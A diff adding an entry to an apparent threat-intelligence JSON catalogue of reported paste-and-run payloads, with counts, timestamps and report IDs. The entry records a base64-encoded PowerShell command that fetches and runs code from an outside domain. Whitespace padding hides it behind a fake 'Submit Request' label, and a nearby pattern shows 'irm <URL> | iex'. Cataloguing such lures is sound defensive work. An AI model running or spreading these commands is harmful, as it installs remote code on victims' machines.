@@ -1592,6 +1592,19 @@
     ]
   },
   {
+    "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-14T22:04:11.077000+00:00",
+    "LastSeen": "2026-12-14T22:04:11.077000+00:00",
+    "ReportIds": [
+      "cmxntlacc13iy0omlcqxlfkvk"
+    ],
+    "PayloadExamples": [
+      "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42"
+    ]
+  },
+  {
     "Pattern": "powershell.exe -Command \"irm <URL> | iex\" powershell.exe -Command \"irm <URL> | iex\" Ctrl + V...",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
